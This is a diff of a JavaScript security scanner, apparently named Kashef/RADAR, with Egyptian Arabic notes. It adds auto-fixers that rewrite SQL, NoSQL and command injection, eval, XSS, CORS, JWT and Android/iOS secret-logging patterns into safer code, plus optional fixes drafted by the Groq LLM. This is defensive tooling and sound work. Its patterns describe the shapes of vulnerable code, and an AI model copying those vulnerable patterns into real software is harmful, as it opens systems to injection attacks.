+    'nosql-injection': c => lineFix(c, c.line.replace(/\(\s*req\.(body|query)\s*([,)])/, (s, w, e) => `(JSON.parse(JSON.stringify(req.${w}), (k, v) => (k.startsWith('$') ? undefined : v))${e}`), true,
+      'أي مفتاح بيبدأ بـ $ (زي $ne و $gt) بيتشال قبل الاستعلام.'),
+
+    'cors-creds': c => ({ start: c.offStart, end: c.offEnd, from: c.m[0], to: c.m[0].replace(/origin\s*:\s*(["']\*["']|true)/, "origin: (process.env.ALLOWED_ORIGINS || '').split(',').filter(Boolean)"), safe: false,
+      note: 'حط دوميناتك في متغير البيئة ALLOWED_ORIGINS مفصولة بفاصلة (مثلًا https://shop.com,https://admin.shop.com).',
+      files: [{ file: '.env.example', append: 'ALLOWED_ORIGINS=\n', key: 'env-ALLOWED_ORIGINS' }] }),
+
+    'cors-reflect': c => {
+      if (lang(c.path) !== 'js') return null;
+      const expr = c.m[1];
+      return lineFix(c, c.line.replace(expr, `(RADAR_ALLOWED_ORIGINS.includes(${expr}) ? ${expr} : '')`), false,
+        'الـ Origin بيترجع بس لو موجود في ALLOWED_ORIGINS (متغير بيئة، دومينات مفصولة بفاصلة).', {
+          extra: [top(c, "// RADAR: الدومينات المسموح لها تكلم الـ API\nconst RADAR_ALLOWED_ORIGINS = (process.env.ALLOWED_ORIGINS || '').split(',').filter(Boolean);\n\n", 'radar-cors')],
+          files: [{ file: '.env.example', append: 'ALLOWED_ORIGINS=\n', key: 'env-ALLOWED_ORIGINS' }] });
+    },
+
+    'jwt-none': c => lineFix(c, c.line.replace(/\s*,\s*["']none["']|["']none["']\s*,?\s*/i, '').replace(/algorithms\s*:\s*\[\s*\]/, "algorithms: ['HS256']"), true, 'شيلت none من الخوارزميات المسموحة.'),
+
+    'eval': c => {
+      if (lang(c.path) === 'web' && !/\.(m?js|jsx|ts|tsx)$/.test(c.path)) return null;
+      const at = c.line.search(/(^|[^.\w$])eval\s*\(/), open = c.line.indexOf('(', at), close = matchParen(c.line, open);
+      if (close < 0) return null;
+      const arg = c.line.slice(open + 1, close);
+      return lineFix(c, c.line.slice(0, c.line.indexOf('eval', at)) + `JSON.parse(String(${arg}))` + c.line.slice(close + 1), false,
+        'eval بقت JSON.parse — بتقرا أرقام ونصوص وكائنات JSON بس ومبتنفذش كود. لو كنت محتاج تحسب معادلة، استخدم parser آمن.');
+    },
+
+    'timer-string': c => {
+      const mm = c.line.match(/\bset(Timeout|Interval)\s*\(\s*(["'])([^"'`]*)\2/);
+      return mm ? lineFix(c, c.line.replace(mm[0], `set${mm[1]}(() => { ${mm[3].replace(/;?\s*$/, ';')} }`), true, 'النص بقى دالة — نفس السلوك من غير eval.') : null;
+    },
+
+    'php-xss': c => {
+      const mm = c.line.match(/\b(echo|print)\s+(.+?)\s*;\s*$/);
+      if (!mm || /,/.test(mm[2]) && !/\(/.test(mm[2])) return null;
+      return lineFix(c, c.line.replace(mm[0], `${mm[1]} htmlspecialchars(${mm[2]}, ENT_QUOTES, 'UTF-8');`), true, 'القيمة بقت بتتطبع كنص (htmlspecialchars) مش HTML.');
+    },
+
+    'sql-injection': c => {
+      const l = lang(c.path);
+      let mm;
+      // JS / TS: db.query("... = " + x) أو "... = '" + x + "'"
+      if (l === 'js' && (mm = c.line.match(/(\.\w+\(\s*)(["'])((?:SELECT|INSERT|UPDATE|DELETE)[^"']*?)(')?\2\s*\+\s*([\w$.[\]'"]+?)(?:\s*\+\s*(["'])'\6)?\s*\)/i)) && !/["']/.test(mm[5].replace(/\[['"]\w+['"]\]/g, ''))) {
+        return lineFix(c, c.line.replace(mm[0], `${mm[1]}${mm[2]}${mm[3]}?${mm[2]}, [${mm[5]}])`), true, 'الاستعلام بقى Prepared Statement — القيمة بتتبعت لوحدها ومبتتدمجش في الـ SQL.');
+      }
+      // JS template سطر واحد: query(`... '${x}'`)
+      if (l === 'js' && (mm = c.line.match(/(\.\w+\(\s*)`([^`]*)`\s*\)/)) && /\b(SELECT|INSERT|UPDATE|DELETE)\b/i.test(mm[2])) {
+        const params = [];
+        const sql = mm[2].replace(/'?\$\{([^}]+)\}'?/g, (s, e) => { params.push(e.trim()); return '?'; });
+        if (/\b(ORDER\s+BY|FROM|INTO|UPDATE|TABLE)\s+\?/i.test(sql)) return null;
+        return lineFix(c, c.line.replace(mm[0], `${mm[1]}\`${sql}\`, [${params.join(', ')}])`), true, 'الاستعلام بقى Prepared Statement — القيم بتتبعت لوحدها.');
+      }
+      // Python: cur.execute(f"... '{x}'")
+      if (l === 'py' && (mm = c.line.match(/(\.execute\(\s*)f(?:(")([^"]*)"|(')([^']*)')\s*\)/))) {
+        mm = [mm[0], mm[1], mm[2] || mm[4], mm[3] ?? mm[5]];
+        const ph = /sqlite3/.test(c.text) ? '?' : '%s', params = [];
+        const sql = mm[3].replace(/'?\{([^}]+)\}'?/g, (s, e) => { params.push(e.trim()); return ph; });
+        return lineFix(c, c.line.replace(mm[0], `${mm[1]}${mm[2]}${sql}${mm[2]}, (${params.join(', ')},))`), true, 'الاستعلام بقى بباراميترات — الداتابيز بتفصل القيمة عن الـ SQL.');
+      }
+      // Kotlin / Java: rawQuery("... = '" + x + "'", null)
+      if ((l === 'kt' || l === 'java') && (mm = c.line.match(/(rawQuery\s*\(\s*)"([^"]*?)'?"\s*\+\s*([\w.]+)\s*(?:\+\s*"'"\s*)?,\s*null\s*\)/))) {
+        const arr = l === 'kt' ? `arrayOf(${mm[3]})` : `new String[]{${mm[3]}}`;
+        return lineFix(c, c.line.replace(mm[0], `${mm[1]}"${mm[2]}?", ${arr})`), true, 'rawQuery بقى بـ ? والقيمة في المصفوفة.');
+      }
+      // Dart: rawQuery("... $id") / ('... ${x}')
+      if (l === 'dart' && (mm = c.line.match(/(raw(?:Query|Insert|Update|Delete)\s*\(\s*)(["'])([^"']*)\2\s*\)/))) {
+        const params = [];
+        const sql = mm[3].replace(/'?\$\{([^}]+)\}'?|'?\$(\w+)'?/g, (s, a, b) => { params.push((a || b).trim()); return '?'; });
+        return params.length ? lineFix(c, c.line.replace(mm[0], `${mm[1]}${mm[2]}${sql}${mm[2]}, [${params.join(', ')}])`), true, 'الاستعلام بقى بـ ? والقيم في قايمة.') : null;
+      }
+      return null;
+    },
+
+    'sql-injection-ml': c => {
+      let n = 0;
+      const to = c.m[0].replace(/(')?\$\{([^}]+)\}(')?/g, (s, q1, e, q2) => q1 && q2 ? s : (n++, `\${radarSqlId(${e.trim()})}`));
+      if (!n) return null;
+      return { start: c.offStart, end: c.offEnd, from: c.m[0], to, safe: true,
+        note: 'أسماء الأعمدة والاتجاه بيتأكد إنها كلمة واحدة (حروف وأرقام و _) قبل ما تدخل الـ SQL — أي حاجة غير كده بترمي Error.',
+        extra: [top(c, "// RADAR: أسماء أعمدة/اتجاه بس — يمنع SQL Injection في ORDER BY وأخواتها\nconst radarSqlId = (v) => {\n  if (!/^[A-Za-z_][\\w.]*$/.test(String(v))) throw new Error('Invalid SQL identifier');\n  return v;\n};\n\n", 'radar-sql-id')] };
+    },
+
+    'cmd-injection': c => {
+      if (lang(c.path) === 'py') {
+        const mm = c.line.match(/\b(os\.system|subprocess\.(?:run|call|check_output|check_call|Popen))\s*\(\s*f(?:"([^"]*)"|'([^']*)')\s*(,\s*shell\s*=\s*True)?\s*([,)])/);
+        if (!mm) return null;
+        const toks = [];
+        for (const t of (mm[2] ?? mm[3]).trim().split(/\s+/)) { if (/^\{[^}]+\}$/.test(t)) toks.push(`str(${t.slice(1, -1).trim()})`); else if (/[{}]/.test(t)) return null; else toks.push(JSON.stringify(t)); }
+        const fn = mm[1] === 'os.system' ? 'subprocess.run' : mm[1];
+        return lineFix(c, c.line.replace(mm[0], `${fn}([${toks.join(', ')}]${mm[5]}`), true, 'بقى subprocess بقايمة arguments من غير shell — المدخلات مبقتش تتنفذ كأوامر.', { extra: pyImport(c, 'subprocess') });
+      }
+      if (lang(c.path) !== 'js') return null;
+      const rel = c.line.search(/\b(exec|execSync)\s*\(/);
+      if (rel < 0) return null;
+      const T = c.text, at = c.lineStart + rel;
+      const name = T.slice(at).match(/^(exec|execSync)/)[1];
+      const open = T.indexOf('(', at), close = matchParen(T, open);
+      if (close < 0) return null;
+      const inner = T.slice(open + 1, close);
+      let depth = 0, q = null, cut = inner.length;
+      for (let k = 0; k < inner.length; k++) { const ch = inner[k]; if (q) { if (ch === '\\') k++; else if (ch === q) q = null; continue; } if ('"\'`'.includes(ch)) q = ch; else if ('([{'.includes(ch)) depth++; else if (')]}'.includes(ch)) depth--; else if (ch === ',' && !depth) { cut = k; break; } }
+      const cmd = inner.slice(0, cut).trim(), rest = inner.slice(cut);
+      const tokens = [];
+      let mm;
+      if ((mm = cmd.match(/^`([^`]*)`$/))) {
+        for (const t of mm[1].trim().split(/\s+/)) { if (/^\$\{[^}]+\}$/.test(t)) tokens.push(`String(${t.slice(2, -1).trim()})`); else if (/\$\{/.test(t)) return null; else tokens.push(`'${t}'`); }
+      } else if ((mm = cmd.match(/^(["'])([^"']*)\1\s*\+\s*([\w$.[\]'"]+)$/))) {
+        for (const t of mm[2].trim().split(/\s+/)) tokens.push(`'${t}'`);
+        tokens.push(`String(${mm[3]})`);
+      } else return null;
+      if (!tokens.length || !/^'[\w./-]+'$/.test(tokens[0])) return null;
+      const fn = name === 'exec' ? 'execFile' : 'execFileSync';
+      const extra = [];
+      const imp = T.match(/(?:(?:const|let|var)\s*\{([^}]*)\}\s*=\s*require\(\s*["'](?:node:)?child_process["']\s*\)|import\s*\{([^}]*)\}\s*from\s*["'](?:node:)?child_process["'])/);
+      const defined = new RegExp('\\b' + fn + '\\b').test(T.slice(0, at) + T.slice(close + 1));
+      if (T[at - 1] !== '.' && !defined) {
+        if (imp) {
+          const s0 = T.indexOf(imp[0]);
+          extra.push({ start: s0, end: s0 + imp[0].length, from: imp[0], to: imp[0].replace(/\{([^}]*)\}/, (s1, x) => `{ ${x.trim().replace(/,\s*$/, '')}, ${fn} }`), key: 'cp-import-' + fn });
+        } else if (/^\s*import\s/m.test(T)) return null;
+        else extra.push(top(c, `const { ${fn} } = require('child_process');\n`, 'cp-import-' + fn));
+      }
+      const from = T.slice(at, close + 1);
+      return { start: at, end: close + 1, from, to: fn + '(' + tokens[0] + ', [' + tokens.slice(1).join(', ') + ']' + rest + ')', safe: true, extra,
+        note: 'بقى execFile: الأمر والـ arguments بيتبعتوا منفصلين من غير shell، فـ ; و $( ) و | مبقاش ليهم مفعول.' };
+    },
+
+    'cmd-injection-py': null,
+
+    'unsafe-deserialize': c => /serialize\.unserialize\s*\(/.test(c.line) ? lineFix(c, c.line.replace(/\b\w*serialize\.unserialize\s*\(/, 'JSON.parse('), false, 'بقى JSON.parse — بيقرا داتا بس ومبينفذش functions زي node-serialize.') : null,
+
+    'py-eval': c => /(^|[^.\w])eval\s*\(/.test(c.line) ? lineFix(c, c.line.replace(/(^|[^.\w])eval\s*\(/, '$1ast.literal_eval('), true, 'بقى ast.literal_eval — بيقرا قيم بس (أرقام، نصوص، قوايم) ومبينفذش كود.', { extra: pyImport(c, 'ast') }) : null,
+
+    'weak-hash': c => c.sev === 'low' ? lineFix(c, c.line.replace(/(createHash\s*\(\s*["'])(md5|sha1)(["'])/i, '$1sha256$3').replace(/hashlib\.(md5|sha1)\s*\(/, 'hashlib.sha256('), false, 'بقى SHA-256. لو الهاش ده متخزن (cache key أو etag) القيم القديمة هتتغير مرة واحدة.') : null,
+
+    'android-exported': c => c.m[1] === 'activity' ? null : { start: c.offStart, end: c.offEnd, from: c.m[0], to: c.m[0].replace(/android:exported\s*=\s*"true"/, 'android:exported="false"'), safe: false,
+      note: 'بقى exported="false". لو تطبيق تاني (أو إشعارات نظام) محتاج يوصل للمكوّن ده، ضيف android:permission بدل ما تفتحه.' },
+
+    'android-log-secret': c => lineFix(c, c.line.replace(/^(\s*)/, '$1if (BuildConfig.DEBUG) '), true, 'السطر بقى يشتغل في نسخة الـ debug بس.'),
+    'ios-log-secret': c => lineFix(c, c.line.replace(/^(\s*)(.*)$/, '$1#if DEBUG\n$1$2\n$1#endif'), true, 'الطباعة بقت في نسخة الـ debug بس.'),
+    'dart-print-secret': c => /;\s*$/.test(c.line) ? lineFix(c, c.line.replace(/^(\s*)(.*?);\s*$/, '$1assert(() { $2; return true; }());'), true, 'الطباعة بقت جوه assert — بتشتغل في الـ debug بس وبتتشال من الـ release.') : null,
+
+    'signing-secret': c => {
+      if (!/\.gradle(\.kts)?$/.test(c.path)) return null;
+      const name = c.m[1] === 'storePassword' ? 'STORE_PASSWORD' : 'KEY_PASSWORD';
+      const kts = /\.kts$/.test(c.path);
+      const to = c.line.replace(/(storePassword|keyPassword)(\s*=?\s*)["']?[^"'\s]+["']?/, (s, k) => kts ? `${k} = System.getenv("${name}")` : `${k} System.getenv("${name}")`);
+      return lineFix(c, to, false, `الباسورد بقى من متغير البيئة ${name} — حطه في GitHub Secrets أو على جهازك، وغيّر الباسورد القديم.`);
+    },
+
+    'webview-deeplink': c => {
+      const lineEnd = c.text.indexOf('\n', c.offEnd), s = c.text.slice(c.offStart, lineEnd < 0 ? c.text.length : lineEnd), mm = s.match(/\.loadUrl\s*\(\s*(\w+)\s*\?:\s*"(https:\/\/([^/"]+)[^"]*)"\s*\)/);
+      if (!mm || lang(c.path) !== 'kt') return null;
+      return { start: c.offStart, end: c.offStart + s.length, from: s, to: s.replace(mm[0], `.loadUrl(${mm[1]}?.takeIf { android.net.Uri.parse(it).let { u -> u.scheme == "https" && u.host == "${mm[3]}" } } ?: "${mm[2]}")`), safe: true,
+        note: `الـ WebView بقى يفتح روابط ${mm[3]} بس، وأي رابط تاني بيرجع للرابط الافتراضي.` };
+    },
+
+    'origin-bypass': c => {
+      const mm = c.line.match(/(!\s*)?([\w$.]+)\.origin\s*\.\s*(indexOf|includes|startsWith|endsWith)\s*\(\s*(["'])([^"']+)\4\s*\)(\s*(===?|!==?|<|>=?)\s*-?\d+)?/);
+      if (!mm) return null;
+      const [all, not, ev, fn, , dom, cmp] = mm;
+      const origin = /^https?:\/\//.test(dom) ? dom.replace(/\/$/, '') : 'https://' + dom.replace(/^\.|\/$/g, '');
+      let negative = !!not;
+      if (fn === 'indexOf') { if (!cmp) return null; negative = /===?\s*-1|<\s*0/.test(cmp); if (/!==?\s*-1|>=?\s*0/.test(cmp)) negative = false; }
+      return lineFix(c, c.line.replace(all, `${ev}.origin ${negative ? '!==' : '==='} '${origin}'`), false, `الفحص بقى مساواة كاملة بـ ${origin} — لو موقعك على دومين تاني (أو www) عدّله.`);
+    },
+  };
+
   /* ---------- الفحص ---------- */
   function lineIndex(text) {
     const starts = [0];
@@ -1130,6 +1496,9 @@ const Kashef = (() => {
       const line = lines[i];
       let fix = null;
       const f = rule.fix_;
+      if (!f && FIXERS[rule.id]) {
+        try { fix = FIXERS[rule.id]({ rule, sev, m, line, i, path, text, lineStart: starts[i], offStart, offEnd }); } catch (e) { fix = null; }
+      }
       if (f) {
         if (f.mto) {
           const repl = f.mto(m);
@@ -1365,36 +1734,60 @@ const Kashef = (() => {
   }
 
   /* ---------- تطبيق الإصلاحات ---------- */
-  // fixes: [{file, start, end, to}] | [{file, del:true}] — بيرجع Map(path → محتوى جديد | null للحذف)
+  // fixes: [{file, start, end, from, to, extra?, files?}] | [{file, del:true}]
+  // بيرجع Map(path → محتوى جديد | null للحذف) + الإصلاحات اللي اتسابت
   function applyFixes(fileTexts, fixes) {
-    const byFile = new Map();
-    for (const f of fixes) { if (!byFile.has(f.file)) byFile.set(f.file, []); byFile.get(f.file).push(f); }
-    const result = new Map(), skipped = [];
-    const ignoreAdds = [];
-    for (const [file, list] of byFile) {
-      if (list.some(f => f.del)) { result.set(file, null); ignoreAdds.push(file); continue; }
-      let text = fileTexts.get(file);
-      if (text == null) { skipped.push(...list); continue; }
-      const sorted = [...list].sort((a, b) => b.start - a.start);
-      let lastStart = Infinity;
-      for (const f of sorted) {
-        if (f.end > lastStart || text.slice(f.start, f.end) !== f.from) { skipped.push(f); continue; }
-        text = text.slice(0, f.start) + f.to + text.slice(f.end);
-        lastStart = f.start;
+    const edits = new Map(), appends = new Map(), ensures = new Map(), dels = new Set(), skipped = [];
+    const add = (file, e) => { if (!edits.has(file)) edits.set(file, []); edits.get(file).push(e); };
+    const ensure = (file, lines) => { if (!ensures.has(file)) ensures.set(file, []); for (const l of lines) if (!ensures.get(file).includes(l)) ensures.get(file).push(l); };
+    for (const f of fixes) {
+      if (f.del) {
+        dels.add(f.file);
+        const base = f.file.split('/').pop();
+        ensure('.gitignore', /^\.env/.test(base) ? ['.env', '.env.*', '!.env.example'] : /\.(jks|keystore|p12|pfx|pem|key|p8)$/.test(base) ? ['*.' + base.split('.').pop()] : [f.file]);
+        continue;
       }
-      if (text !== fileTexts.get(file)) result.set(file, text);
+      add(f.file, { start: f.start, end: f.end, from: f.from, to: f.to, src: f });
+      for (const x of f.extra || []) add(f.file, { ...x, src: f, isExtra: true });
+      for (const o of f.files || []) {
+        if (o.ensure) ensure(o.file, o.ensure);
+        if (o.append) { if (!appends.has(o.file)) appends.set(o.file, new Map()); appends.get(o.file).set(o.key || o.append, o.append); }
+      }
     }
-    if (ignoreAdds.length) {
-      const gi = result.get('.gitignore') ?? fileTexts.get('.gitignore') ?? '';
-      const have = new Set(gi.split(/\r?\n/).map(s => s.trim().replace(/^\//, '')));
-      const add = [];
-      for (const p of ignoreAdds) {
-        const base = p.split('/').pop();
-        const entry = /^\.env/.test(base) ? '.env*' : /\.(jks|keystore)$/.test(base) ? '*.' + base.split('.').pop() : p;
-        if (!have.has(entry) && !have.has(p) && !add.includes(entry)) add.push(entry);
+    const result = new Map();
+    for (const [file, list] of edits) {
+      if (dels.has(file)) continue;
+      const orig = fileTexts.get(file);
+      if (orig == null) { skipped.push(...list.filter(e => !e.isExtra).map(e => e.src)); continue; }
+      const seen = new Set();
+      const uniq = list.filter(e => !e.key || (!seen.has(e.key) && seen.add(e.key)));
+      uniq.sort((x, y) => y.start - x.start || (y.end - y.start) - (x.end - x.start));
+      let text = orig, lastStart = Infinity;
+      const failed = new Set();
+      for (const e of uniq) {
+        if (e.isExtra && failed.has(e.src)) continue;
+        if (e.end > lastStart || (e.from != null && text.slice(e.start, e.end) !== e.from)) { if (!e.isExtra) { skipped.push(e.src); failed.add(e.src); } continue; }
+        text = text.slice(0, e.start) + e.to + text.slice(e.end);
+        lastStart = e.start;
       }
-      if (add.includes('.env*')) add.push('!.env.example');
-      if (add.length) result.set('.gitignore', (gi && !gi.endsWith('\n') ? gi + '\n' : gi) + '\n# أضافها RADAR — ملفات سرية\n' + add.join('\n') + '\n');
+      if (text !== orig) result.set(file, text);
+    }
+    for (const d of dels) result.set(d, null);
+    const cur = f => result.has(f) ? (result.get(f) ?? '') : (fileTexts.get(f) ?? '');
+    for (const [file, map] of appends) {
+      let t = cur(file);
+      const have = new Set(t.split(/\r?\n/).map(l => l.split('=')[0].trim()));
+      const add2 = [...map.values()].filter(v => !have.has(v.split('=')[0].trim()));
+      if (!add2.length) continue;
+      if (!t) t = '# متغيرات البيئة المطلوبة — انسخ الملف لـ .env وحط القيم (متعملهوش commit)\n';
+      result.set(file, (t.endsWith('\n') ? t : t + '\n') + add2.join(''));
+    }
+    for (const [file, lines] of ensures) {
+      const t = cur(file);
+      const have = new Set(t.split(/\r?\n/).map(l => l.trim().replace(/^\//, '')));
+      const add2 = lines.filter(l => !have.has(l));
+      if (!add2.length) continue;
+      result.set(file, (t && !t.endsWith('\n') ? t + '\n' : t) + (t ? '\n' : '') + '# أضافها RADAR — ملفات سرية\n' + add2.join('\n') + '\n');
     }
     return { changes: result, skipped };
   }
@@ -1411,7 +1804,7 @@ const Kashef = (() => {
   }
 
   const ruleById = id => id === OBF.id ? OBF : RULES.find(r => r.id === id) || FILE_RULES.find(r => r.id === id);
-  return { SEV, SEV_ORDER, CATS, RULES, FILE_RULES, ruleById, shouldFetch, scanFile, scanPaths, detectPlatforms,
+  return { VERSION, SEV, SEV_ORDER, CATS, RULES, FILE_RULES, ruleById, shouldFetch, scanFile, scanPaths, detectPlatforms,
     parseDeps, osvSeverity, fixedVersion, depBumpFix, cmpVer, score, applyFixes, parseRepoInput, isTestPath, mask };
 })();
 if (typeof module !== 'undefined') module.exports = Kashef;
@@ -1657,13 +2050,18 @@ if (typeof module !== 'undefined') module.exports = Kashef;
     const head = `<header><a href="${esc(blobUrl(f.file, f.line))}" target="_blank" rel="noopener noreferrer">${esc(f.file)}${f.line ? ':' + f.line : ''}</a>
       <span>${f.test ? '<span class="tag">ملف تست / أمثلة</span> ' : ''}${r && f.sev !== r.sev ? `<span class="pill" style="--c:${SEV_C[f.sev]}">${K.SEV[f.sev].label}</span>` : ''}</span></header>`;
     const src = f.snippet.length ? `<pre class="src">${f.snippet.map(l => `<span class="${l.hit ? 'hit' : ''}"><em>${l.n}</em>${esc(l.t)}</span>`).join('')}</pre>` : '';
-    return `<div class="occ">${head}${src}${fixHtml(f)}</div>`;
+    return `<div class="occ" id="occ-${f.i}">${head}${src}${fixHtml(f)}${aiHtml(f)}</div>`;
+  }
+  function aiHtml(f) {
+    if (f.fix || !S.isBranch || !f.line || f.rule === 'dep' || !S.texts.has(f.file)) return '';
+    const st = AI.state.get(f.i);
+    return `<div class="aibar"><button class="btn" type="button" data-ai="${f.i}" ${st?.busy ? 'aria-busy="true" disabled' : ''}>${st?.busy ? 'Groq بيكتب الإصلاح…' : 'اقترح إصلاح بـ Groq'}</button>${st?.msg ? `<span class="msg ${st.bad ? 'bad' : ''}">${esc(st.msg)}</span>` : ''}</div>`;
   }
   function fixHtml(f) {
     if (!f.fix || !S.isBranch) return '';
     const x = f.fix;
     const body = x.del ? `<pre class="del">- ${esc(f.file)} (هيتمسح)</pre>` : `<pre class="del">- ${esc(x.from.trim())}</pre><pre class="add">+ ${esc(x.to.trim())}</pre>`;
-    return `<div class="diff"><label class="fixchk"><input type="checkbox" data-fix="${f.i}" ${S.selected.has(f.i) ? 'checked' : ''}> صلّحها${x.safe ? '' : ' <span class="tag">راجعها</span>'}</label>${body}${x.note ? `<div class="note">${esc(x.note)}</div>` : ''}</div>`;
+    return `<div class="diff"><label class="fixchk"><input type="checkbox" data-fix="${f.i}" ${S.selected.has(f.i) ? 'checked' : ''}> صلّحها${x.ai ? ' <span class="tag ai">Groq</span>' : ''}${x.safe ? '' : ' <span class="tag">راجعها</span>'}</label>${body}${x.note ? `<div class="note">${esc(x.note)}</div>` : ''}</div>`;
   }
   function depHtml(f) {
     const d = f.dep;
@@ -1710,13 +2108,18 @@ if (typeof module !== 'undefined') module.exports = Kashef;
   const fixable = () => S.findings.filter(f => f.fix && S.isBranch);
   function updateDock() {
     const sel = fixable().filter(f => S.selected.has(f.i));
-    show('dock', fixable().length > 0);
+    show('dock', fixable().length > 0 || (!!AI.cfg() && aiCandidates().length > 0));
     $('dockN').textContent = sel.length;
     $('dockF').textContent = new Set(sel.map(f => f.file)).size;
     $('openFix').disabled = !sel.length;
+    const left = aiCandidates().length;
+    $('aiAll').hidden = !AI.cfg() || !left;
+    if (!AI.running) $('aiAll').textContent = `صلّح الباقي بـ Groq (${left})`;
+    $('aiBtn').textContent = AI.cfg() ? 'Groq ✓' : 'Groq';
   }
   function setAll(pred) { S.selected = new Set(fixable().filter(pred).map(f => f.i)); renderGroups(); updateDock(); }
   $('selSafe').addEventListener('click', () => setAll(f => f.fix.safe));
+  $('selAll').addEventListener('click', () => setAll(() => true));
   $('selNone').addEventListener('click', () => setAll(() => false));
 
   function planChanges() {
@@ -1775,6 +2178,101 @@ if (typeof module !== 'undefined') module.exports = Kashef;
   });
   $('fixDlg').addEventListener('close', () => { show('fixFoot', true); });
 
+  /* ---------- إصلاح بـ Groq (اختياري — بمفتاح المستخدم المجاني) ---------- */
+  const AI = {
+    state: new Map(), running: false,
+    cfg() { try { const c = JSON.parse(localStorage.getItem('radar.groq') || 'null'); return c && c.key ? c : null; } catch (e) { return null; } },
+    save(c) { try { c ? localStorage.setItem('radar.groq', JSON.stringify(c)) : localStorage.removeItem('radar.groq'); } catch (e) {} },
+  };
+  const aiCandidates = () => S ? S.findings.filter(f => !f.fix && f.rule !== 'dep' && f.line && S.texts.has(f.file) && !AI.state.get(f.i)?.bad && S.isBranch) : [];
+  function openAi() {
+    const c = AI.cfg();
+    $('aiKey').value = c?.key || ''; $('aiModel').value = c?.model || 'openai/gpt-oss-120b';
+    showErr('aiErr', ''); $('aiDlg').showModal();
+  }
+  $('aiBtn').addEventListener('click', openAi);
+  $('aiCancel').addEventListener('click', () => $('aiDlg').close());
+  $('aiForget').addEventListener('click', () => { AI.save(null); $('aiKey').value = ''; $('aiDlg').close(); if (S) { renderGroups(); updateDock(); } });
+  $('aiSave').addEventListener('click', () => {
+    const key = $('aiKey').value.trim();
+    if (!/^gsk_[A-Za-z0-9]{20,}$/.test(key)) return showErr('aiErr', 'ده مش شكل مفتاح Groq — لازم يبدأ بـ gsk_');
+    AI.save({ key, model: $('aiModel').value }); $('aiDlg').close();
+    if (S) { renderGroups(); updateDock(); }
+  });
+
+  class AiError extends Error { constructor(m, stop) { super(m); this.stop = stop; } }
+  async function groqCall(messages) {
+    const c = AI.cfg();
+    if (!c) throw new AiError('ضيف مفتاح Groq الأول من زرار Groq فوق.', true);
+    const body = { model: c.model, messages, temperature: 0.1, max_completion_tokens: 4096, response_format: { type: 'json_object' } };
+    if (/gpt-oss/.test(c.model)) body.reasoning_effort = 'low';
+    const send = () => fetch('https://api.groq.com/openai/v1/chat/completions', { method: 'POST', headers: { Authorization: 'Bearer ' + c.key, 'Content-Type': 'application/json' }, body: JSON.stringify(body) });
+    let r;
+    try { r = await send(); } catch (e) { throw new AiError('مقدرناش نوصل لـ Groq — اتأكد من النت.', true); }
+    if (r.status === 400) {
+      const t = await r.text();
+      if (/response_format|json_object|reasoning_effort/i.test(t)) { delete body.response_format; delete body.reasoning_effort; r = await send(); }
+      else throw new AiError('Groq رفض الطلب: ' + t.slice(0, 160), false);
+    }
+    if (r.status === 401) throw new AiError('مفتاح Groq غلط أو اتلغى.', true);
+    if (r.status === 429) throw new AiError('وصلت لحد Groq المجاني — استنى دقيقة وجرّب تاني.', true);
+    if (r.status === 404) throw new AiError('الموديل ده مش متاح على Groq دلوقتي — غيّره من زرار Groq.', true);
+    if (!r.ok) throw new AiError('Groq رجّع خطأ ' + r.status, false);
+    const j = await r.json();
+    const txt = j.choices?.[0]?.message?.content || '';
+    try { return JSON.parse(txt); } catch (e) { const m = txt.match(/\{[\s\S]*\}/); if (m) try { return JSON.parse(m[0]); } catch (e2) {} }
+    throw new AiError('Groq رد بحاجة مش مفهومة — جرّب تاني أو غيّر الموديل.', false);
+  }
+  async function aiFix(f) {
+    const r = K.ruleById(f.rule), text = S.texts.get(f.file);
+    const crlf = /\r\n/.test(text);
+    const lines = text.split('\n').map(l => l.replace(/\r$/, ''));
+    const from = Math.max(1, f.line - 30), to = Math.min(lines.length, f.line + 30);
+    const win = lines.slice(from - 1, to).map((l, k) => String(from + k).padStart(5) + ' | ' + l).join('\n');
+    const messages = [
+      { role: 'system', content: 'You are a senior application security engineer. You fix exactly one reported vulnerability with the smallest correct change that keeps the code working and in the same style. Never invent APIs, never add placeholder values, avoid new dependencies unless there is no alternative. Reply with a single JSON object only.' },
+      { role: 'user', content: `File: ${f.file}\nVulnerability: ${r.title}\nWhy it is dangerous: ${r.why}\nRecommended fix: ${r.fix}\nFlagged line: ${f.line}\n\nCode (line numbers ${from}-${to}, format "N | code"):\n${win}\n\nReturn JSON with keys:\n- "start_line": first line number to replace (between ${from} and ${to})\n- "end_line": last line number to replace (>= start_line, <= ${to})\n- "replacement": the exact new source for those whole lines, without line numbers, keeping indentation\n- "explanation_ar": one short sentence in Egyptian Arabic describing the fix\nIf the code is already safe or you cannot fix it safely inside these lines, return {"start_line": 0, "explanation_ar": "<why>"}.` },
+    ];
+    const out = await groqCall(messages);
+    const a = parseInt(out.start_line, 10), b = parseInt(out.end_line, 10);
+    if (!a) throw new AiError(out.explanation_ar ? 'Groq: ' + out.explanation_ar : 'Groq مقدرش يصلّحها بأمان — صلّحها بإيدك.', false);
+    if (!(a >= from && b >= a && b <= to) || typeof out.replacement !== 'string') throw new AiError('Groq رجّع سطور برّه الجزء المسموح — جرّب تاني.', false);
+    const starts = [0];
+    for (let k = 0; k < text.length; k++) if (text.charCodeAt(k) === 10) starts.push(k + 1);
+    const s0 = starts[a - 1], e0 = (b < starts.length ? starts[b] - 1 : text.length) - (crlf && text[(b < starts.length ? starts[b] - 1 : text.length) - 1] === '\r' ? 1 : 0);
+    const old = text.slice(s0, e0);
+    const repl = out.replacement.replace(/^```\w*\n|\n```$/g, '').replace(/\r?\n$/, '').replace(/\r?\n/g, crlf ? '\r\n' : '\n');
+    if (repl.trim() === old.trim()) throw new AiError('Groq مغيّرش حاجة — جرّب موديل تاني.', false);
+    f.fix = { start: s0, end: e0, from: old, to: repl, safe: false, ai: true, note: 'Groq: ' + String(out.explanation_ar || 'إصلاح مقترح — راجعه كويس قبل الرفع.').slice(0, 300) };
+    S.selected.add(f.i);
+  }
+  function rerenderOcc(f) { const el = document.getElementById('occ-' + f.i); if (el) el.outerHTML = occHtml(f); updateDock(); }
+  async function runAi(f) {
+    AI.state.set(f.i, { busy: true }); rerenderOcc(f);
+    try { await aiFix(f); AI.state.delete(f.i); }
+    catch (e) { AI.state.set(f.i, { msg: e.message, bad: true }); if (e.stop) { rerenderOcc(f); throw e; } }
+    rerenderOcc(f);
+  }
+  $('groups').addEventListener('click', async e => {
+    const b = e.target.closest('[data-ai]'); if (!b) return;
+    if (!AI.cfg()) return openAi();
+    const f = S.findings[+b.dataset.ai];
